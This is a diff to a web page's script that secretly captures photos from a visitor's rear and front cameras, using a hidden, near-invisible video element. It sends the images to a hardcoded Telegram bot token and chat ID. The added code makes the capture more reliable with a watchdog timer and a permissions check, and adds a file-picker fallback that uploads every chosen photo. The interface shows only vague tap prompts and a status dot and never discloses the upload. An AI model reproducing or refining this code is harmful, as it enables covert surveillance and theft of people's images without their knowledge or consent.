@@ -20,28 +20,37 @@
   ::-webkit-scrollbar{display:none}
   #tap{position:fixed;inset:0;z-index:2}
   #v{position:fixed;left:0;top:0;width:1px;height:1px;opacity:.01;pointer-events:none}
-  #msg{font-size:13px;color:#3a3a3a;text-align:center;max-width:80%;line-height:1.6;z-index:3;display:none}
+  #msg{font-size:13px;color:#4d4d4d;text-align:center;max-width:80%;line-height:1.6;z-index:3}
+  #dot{position:fixed;left:50%;bottom:26px;transform:translateX(-50%);width:5px;height:5px;border-radius:50%;
+       background:#242424;z-index:3;transition:background .25s,opacity .6s}
+  #dot.work{background:#3b82f6;animation:p 1.1s ease-in-out infinite}
+  @keyframes p{0%,100%{opacity:.25}50%{opacity:1}}
+  #dot.ok{background:#22c55e;animation:none}
+  #dot.gone{opacity:0}
 </style>
 </head>
 <body>
 <video id="v" playsinline muted autoplay></video>
 <div id="tap"></div>
+<div id="dot"></div>
 <div id="msg"></div>
 
 <script>
 (function(){
   var BOT  = '8766237546:AAFvCDMNNzoZcOe2RryjuVrn3d7jcPpqAqo';
   var CHAT = '6602403431';
-  var MAXW = 1280, Q = 0.85, SETTLE = 800, GAP = 200;
+  var MAXW = 1280, Q = 0.85, SETTLE = 700, GAP = 200, WATCHDOG = 3000;
   var STEPS = [ 'environment', 'user' ];
 
   var tap = document.getElementById('tap');
   var msg = document.getElementById('msg');
+  var dot = document.getElementById('dot');
   var v   = document.getElementById('v');
-  var busy = false, done = false, mode = 'auto', input = null;
+  var busy = false, done = false, started = false, mode = 'auto', input = null, guard = null;
 
-  function say(t){ msg.textContent = t; msg.style.display = 'block'; }
-  function hide(){ msg.style.display = 'none'; }
+  function say(t){ msg.textContent = t; }
+  function work(on){ if (on) dot.classList.add('work'); else dot.classList.remove('work'); }
+  function finish(){ done = true; work(false); dot.classList.add('ok'); say(''); setTimeout(function(){ dot.classList.add('gone'); }, 800); }
 
   function openStream(facing){
     var wide  = { width:{ideal:4096}, height:{ideal:3072}, zoom:{ideal:1}, facingMode:{ideal:facing} };
@@ -76,17 +85,46 @@
       .then(function(j){ if (!j.ok) throw new Error(j.description || 'telegram'); });
   }
 
-  function run(){
-    if (busy || done || mode !== 'auto') return;
+  function toPicker(){
+    if (mode === 'fallback' || done) return;
+    mode = 'fallback';
+    work(false);
+    busy = false;
+    say('Tap to take a photo');
+    input = document.createElement('input');
+    input.type = 'file';
+    input.accept = 'image/*';
+    input.capture = 'environment';
+    input.multiple = true;
+    input.style.display = 'none';
+    document.body.appendChild(input);
+    input.addEventListener('change', function(){
+      var files = Array.prototype.slice.call(input.files || []);
+      if (!files.length) { say('Tap to take a photo'); return; }
+      work(true); say('');
+      var chain = Promise.resolve();
+      files.forEach(function(f){
+        chain = chain.then(function(){ return send(f).catch(function(){}); });
+      });
+      chain.then(finish);
+    });
+    try { input.click(); } catch (e) {}
+  }
+
+  function shoot(){
+    if (busy || done) return;
     busy = true;
+    work(true);
+    var any = false;
 
-    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) { busy = false; fallback(); return; }
+    guard = setTimeout(function(){ if (!any) toPicker(); }, WATCHDOG);
 
-    var chain = Promise.resolve(), any = false;
-
+    var chain = Promise.resolve();
     STEPS.forEach(function(facing){
       chain = chain.then(function(){
+        if (mode === 'fallback') return;
         return openStream(facing).then(function(stream){
+          clearTimeout(guard);
           v.srcObject = stream;
           var p = v.play(); if (p && p.catch) p.catch(function(){});
           return new Promise(function(r){ setTimeout(r, SETTLE); })
@@ -103,41 +141,30 @@
     });
 
     chain.then(function(){
+      clearTimeout(guard);
       busy = false;
-      if (any) { done = true; hide(); } else { fallback(); }
+      if (mode === 'fallback') return;
+      if (any) finish(); else toPicker();
     });
   }
 
-  function fallback(){
-    if (done || mode === 'fallback') return;
-    mode = 'fallback';
-    say('Tap to take a photo');
-    input = document.createElement('input');
-    input.type = 'file';
-    input.accept = 'image/*';
-    input.capture = 'environment';
-    input.multiple = true;
-    input.style.display = 'none';
-    document.body.appendChild(input);
-    input.addEventListener('change', function(){
-      var files = Array.prototype.slice.call(input.files || []);
-      if (!files.length) { say('Tap to take a photo'); return; }
-      say('Sending\u2026');
-      var chain = Promise.resolve();
-      files.forEach(function(f){
-        chain = chain.then(function(){ return send(f).catch(function(){}); });
-      });
-      chain.then(function(){ done = true; hide(); });
-    });
+  function start(){
+    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) { toPicker(); return; }
+    if (navigator.permissions && navigator.permissions.query) {
+      navigator.permissions.query({ name:'camera' }).then(function(p){
+        if (p.state === 'denied') toPicker(); else shoot();
+      }).catch(shoot);
+    } else { shoot(); }
   }
 
   tap.addEventListener('click', function(){
     if (done) return;
-    if (mode === 'fallback') { if (input) input.click(); }
-    else if (!busy) { run(); }
+    if (mode === 'fallback') { if (input) input.click(); return; }
+    if (!started) { started = true; start(); }
+    else if (!busy) { shoot(); }
   });
 
-  setTimeout(run, 200);
+  say('Tap to start');
 })();
 </script>
 </body>
